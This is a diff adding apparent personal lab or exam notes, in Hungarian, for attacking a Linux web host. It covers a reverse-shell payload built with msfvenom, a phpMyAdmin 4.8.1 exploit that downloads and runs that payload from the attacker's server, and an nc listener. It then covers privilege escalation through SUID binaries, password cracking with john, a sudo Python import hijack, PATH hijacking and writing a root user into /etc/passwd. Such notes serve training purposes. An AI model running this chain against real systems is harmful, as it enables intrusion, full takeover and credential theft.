@@ -1,0 +1,126 @@
+osszefoglalo PHPVAL (gyors)
+
+letoltes
+exploit-db.com: phpmyadmin 4.8.1 10-25
+
+msfvenom -p Linux/x64/shell_reverse_tcp LHOST=sajatip LPORT=4444 -f elf > shell.elf
+
+python3 -m http.server 8000
+
+
+masik terminal:
+sudo nmap -sS -sV tamadoip
+sajatjelszo
+
+dirb http://weboldal /usr/share/wordlists/dirb/common.txt -r (ad egy phpmyadmint)
+
+phpmyadminra belepni
+exploit db: phpmyadmin serulekenyseg ami letoltes fent
+
+megegy masik terminal
+
+cd Downloads/
+ls
+python3 fajlnev.py ip 80 /phpmyadmin pma pmapass "cd /tmp;rm -f /tmp/shell.elf;wget http://sajatip:8000/shell.elf; chmod 777 /tmp/shell.elf;/tmp/shell.elf"
+
+
+listener terminal:
+
+nc -lvp 4444
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+
+
+sudo -l
+3x elbaszni ha nemjo
+
+find / -perm -u=s 2>/dev/null
+
+itt az osszehasonlito: gtfobins.org (gdb serulekeny)
+ha suidbit van rajta kapunk egy parancsot a vegere -p -tirni (shell, filewrite)
+ls -l /usr/bin/gdb
+whoami
+nem mindig mukodik
+
+masik
+ls -l /etc/shadow
+ha nincs jogosultsag
+
+ls -l /etc/group (irasi jogot kell 'w')
+
+ls -l /etc/passwd (root root, + a vegen):
+getfacl /etc/passwd (user:josh:rw-) josh tud irni eleg josha valni
+
+cat /etc/passwd (ha pl: bob:$...: az jelszo)
+
+vscodeba elmenteni:
+kimasolni a kettospont kozottieket bob:bemasolnivalo:::::: (amennyi kettospont van annyit irni a vegere)
+
+megegyterminal
+
+ls
+sudo john bobjelszo(igy van lementve vscodeba) --wordlist=/usr/share/wordlists/rockyou.txt --format=crypt
+student jelszo
+jelszo megvan: kingong pl
+
+vissza az elozobe:
+
+su bob
+jelszava
+
+bobba vagyok:
+sudo -l
+jelszava
+
+bob tudja juliet neveben parancsot futtatni
+cd /home/bob
+find / -perm -u=s 2>/dev/null (hatha van uj faj)
+ha nincs
+ls
+(juliet cucca a bob homeban)
+cat juliet.py
+
+import valami pl random van benne
+
+echo 'import pty;print("most indul a shell);pty.spawn('/bin/bash')" > random.py
+python3 fajl.py
+
+sudo -u juliet /usr/bin/python3 /home/bob/pwesent_from_juliet.py (ezt kimasolni az elejerol)
+
+sudo -l
+find / -perm -u=s 2>/dev/null
+ugyanaz csak josh message is van
+
+cd/home/juliet
+
+ls -l
+
+cat message_from_josh.c
+./message_from_josh
+(ha programfuttatas van benne)
+megkerdezni gpt-t milyen program fut: megmondja hogy pl df
+
+echo "bash" > df
+chmod +x df
+./message_from_josh meg nincs benne a pathban!
+echo $PATH (ezt copyzni)
+pwd :(/home/juliet et kapunk)
+export PATH=/home/juliet:ide be pastelni space nelkul
+export PATH=/home/juliet:$PATH (ez is jo)
+
+./message_from_josh
+
+indult a shell joshhal:
+
+openssl passwd -5 alma : ad egy jelszo hasht azt copyzni (ezt lehet hozni is)
+
+cat /etc/passwd
+elso felhasznalo masodik jelszo (josh:x:1003:... kimasolni)
+vscodeba: hacker:idebemasolni a opensslhasht:0:0::/home/josh:/bin/bash
+
+ezt is lehetne hozni
+echo 'hacker:idebemasolni a opensslhasht:0:0::/home/josh:/bin/bash >> /etc/passwd'
+cat /etc/passwd
+ha ottvan
+
+su hacker
+jelszo pl alma
